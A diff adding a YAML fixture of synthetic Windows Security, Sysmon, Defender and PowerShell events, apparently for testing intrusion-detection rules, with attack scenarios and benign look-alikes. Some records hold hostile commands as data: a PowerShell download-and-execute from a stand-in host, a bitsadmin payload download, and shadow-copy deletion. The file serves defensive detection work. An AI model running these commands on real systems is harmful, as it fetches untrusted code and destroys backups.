@@ -1,0 +1,60 @@
+# Made-up events. The demo replays them and the tests check every rule against them.
+# "at" is seconds from the start of the scenario; "repeat" sends the event several times, one second apart.
+attacks:
+  brute_force:
+    - {channel: Security, event_id: 4625, repeat: 12, data: {TargetUserName: guest, IpAddress: 203.0.113.45, LogonType: "3"}}
+  brute_force_success:
+    - {channel: Security, event_id: 4625, repeat: 6, data: {TargetUserName: alex, IpAddress: 203.0.113.45, LogonType: "10"}}
+    - {at: 20, channel: Security, event_id: 4624, data: {TargetUserName: alex, IpAddress: 203.0.113.45, LogonType: "10"}}
+  password_spray:
+    - {at: 0, channel: Security, event_id: 4625, data: {TargetUserName: admin, IpAddress: 198.51.100.7, LogonType: "3"}}
+    - {at: 5, channel: Security, event_id: 4625, data: {TargetUserName: test, IpAddress: 198.51.100.7, LogonType: "3"}}
+    - {at: 10, channel: Security, event_id: 4625, data: {TargetUserName: backup, IpAddress: 198.51.100.7, LogonType: "3"}}
+    - {at: 15, channel: Security, event_id: 4625, data: {TargetUserName: user, IpAddress: 198.51.100.7, LogonType: "3"}}
+    - {at: 20, channel: Security, event_id: 4625, data: {TargetUserName: support, IpAddress: 198.51.100.7, LogonType: "3"}}
+  user_created:
+    - {channel: Security, event_id: 4720, data: {TargetUserName: helpdesk2, SubjectUserName: alex}}
+  admin_group_change:
+    - {channel: Security, event_id: 4732, data: {TargetUserName: Administrators, TargetSid: S-1-5-32-544, MemberSid: S-1-5-21-1000-1000-1000-1005, SubjectUserName: alex}}
+  log_cleared:
+    - {channel: Security, event_id: 1102, provider: Microsoft-Windows-Eventlog, data: {SubjectUserName: alex}}
+  defender_disabled:
+    - {channel: Microsoft-Windows-Windows Defender/Operational, event_id: 5001, data: {Product Name: Microsoft Defender Antivirus}}
+  malware_detected:
+    - {channel: Microsoft-Windows-Windows Defender/Operational, event_id: 1116, data: {Threat Name: "Trojan:Win32/DemoSample", Path: 'C:\Users\alex\Downloads\invoice.exe'}}
+  suspicious_service:
+    - {channel: System, event_id: 7045, provider: Service Control Manager, data: {ServiceName: WinUpdateHelper, ImagePath: 'cmd.exe /c C:\Windows\Temp\helper.exe', StartType: auto start}}
+  suspicious_task:
+    - {channel: Security, event_id: 4698, data: {SubjectUserName: alex, TaskName: \SystemCheck, TaskContent: '<Exec><Command>powershell.exe</Command><Arguments>-File C:\Users\Public\check.ps1</Arguments></Exec>'}}
+  encoded_powershell:
+    - {channel: Microsoft-Windows-Sysmon/Operational, event_id: 1, data: {User: 'DEMO-PC\alex', Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell.exe -NoProfile -enc VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAnAGQAZQBtAG8AJwA=', ParentImage: 'C:\Windows\explorer.exe'}}
+  download_and_run:
+    - {channel: Microsoft-Windows-PowerShell/Operational, event_id: 4104, data: {ScriptBlockText: 'iex (iwr http://files.example.net/setup.ps1)', ScriptBlockId: demo}}
+  run_key_persistence:
+    - {channel: Microsoft-Windows-Sysmon/Operational, event_id: 13, data: {User: 'DEMO-PC\alex', Image: 'C:\Windows\System32\reg.exe', TargetObject: 'HKU\S-1-5-21-1000\Software\Microsoft\Windows\CurrentVersion\Run\Updater', Details: 'wscript.exe C:\Users\Public\updater.vbs'}}
+  office_spawned_shell:
+    - {channel: Microsoft-Windows-Sysmon/Operational, event_id: 1, data: {User: 'DEMO-PC\alex', Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd.exe /c start report.bat', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE'}}
+  backup_deletion:
+    - {channel: Microsoft-Windows-Sysmon/Operational, event_id: 1, data: {User: 'DEMO-PC\alex', Image: 'C:\Windows\System32\vssadmin.exe', CommandLine: 'vssadmin.exe delete shadows /all /quiet', ParentImage: 'C:\Windows\System32\cmd.exe'}}
+  lolbin_download:
+    - {channel: Microsoft-Windows-Sysmon/Operational, event_id: 1, data: {User: 'DEMO-PC\alex', Image: 'C:\Windows\System32\bitsadmin.exe', CommandLine: 'bitsadmin /transfer job http://files.example.net/tool.exe C:\Users\Public\tool.exe', ParentImage: 'C:\Windows\System32\cmd.exe'}}
+  discovery_burst:
+    - {at: 0, channel: Microsoft-Windows-Sysmon/Operational, event_id: 1, data: {User: 'DEMO-PC\alex', Image: 'C:\Windows\System32\whoami.exe', CommandLine: whoami /all, ParentImage: 'C:\Windows\System32\cmd.exe'}}
+    - {at: 6, channel: Microsoft-Windows-Sysmon/Operational, event_id: 1, data: {User: 'DEMO-PC\alex', Image: 'C:\Windows\System32\systeminfo.exe', CommandLine: systeminfo, ParentImage: 'C:\Windows\System32\cmd.exe'}}
+    - {at: 15, channel: Microsoft-Windows-Sysmon/Operational, event_id: 1, data: {User: 'DEMO-PC\alex', Image: 'C:\Windows\System32\ipconfig.exe', CommandLine: ipconfig /all, ParentImage: 'C:\Windows\System32\cmd.exe'}}
+    - {at: 22, channel: Microsoft-Windows-Sysmon/Operational, event_id: 1, data: {User: 'DEMO-PC\alex', Image: 'C:\Windows\System32\net.exe', CommandLine: net user, ParentImage: 'C:\Windows\System32\cmd.exe'}}
+
+# Everyday activity that looks a little like an attack and must stay quiet.
+benign:
+  - {channel: Security, event_id: 4625, repeat: 3, data: {TargetUserName: alex, IpAddress: 127.0.0.1, LogonType: "2"}}
+  - {at: 10, channel: Security, event_id: 4624, data: {TargetUserName: alex, IpAddress: 127.0.0.1, LogonType: "2"}}
+  - {channel: Security, event_id: 4732, data: {TargetUserName: Users, TargetSid: S-1-5-32-545, MemberSid: S-1-5-21-1000-1000-1000-1005, SubjectUserName: alex}}
+  - {channel: Security, event_id: 4698, data: {SubjectUserName: alex, TaskName: \VendorUpdate, TaskContent: '<Exec><Command>C:\Program Files\Vendor\update.exe</Command></Exec>'}}
+  - {channel: System, event_id: 7045, provider: Service Control Manager, data: {ServiceName: Printer Service, ImagePath: 'C:\Program Files\Printer\service.exe'}}
+  - {channel: System, event_id: 104, provider: Some Other Driver, data: {}}
+  - {channel: Microsoft-Windows-Sysmon/Operational, event_id: 1, data: {User: 'DEMO-PC\alex', Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell.exe -ExecutionPolicy RemoteSigned -File C:\Scripts\backup.ps1', ParentImage: 'C:\Windows\explorer.exe'}}
+  - {channel: Microsoft-Windows-Sysmon/Operational, event_id: 1, data: {User: 'DEMO-PC\alex', Image: 'C:\Windows\System32\cmd.exe', CommandLine: cmd.exe, ParentImage: 'C:\Windows\explorer.exe'}}
+  - {channel: Microsoft-Windows-Sysmon/Operational, event_id: 1, data: {User: 'DEMO-PC\alex', Image: 'C:\Windows\System32\vssadmin.exe', CommandLine: vssadmin list shadows, ParentImage: 'C:\Windows\System32\cmd.exe'}}
+  - {channel: Microsoft-Windows-Sysmon/Operational, event_id: 1, repeat: 5, data: {User: 'DEMO-PC\alex', Image: 'C:\Windows\System32\ipconfig.exe', CommandLine: ipconfig, ParentImage: 'C:\Windows\System32\cmd.exe'}}
+  - {channel: Microsoft-Windows-Sysmon/Operational, event_id: 13, data: {User: 'DEMO-PC\alex', Image: 'C:\Program Files\Music\music.exe', TargetObject: 'HKU\S-1-5-21-1000\Software\Microsoft\Windows\CurrentVersion\Run\Music', Details: 'C:\Program Files\Music\music.exe --minimized'}}
+  - {channel: Microsoft-Windows-PowerShell/Operational, event_id: 4104, data: {ScriptBlockText: 'Invoke-WebRequest https://example.com/report.csv -OutFile report.csv; Start-Process iexplore', ScriptBlockId: demo}}
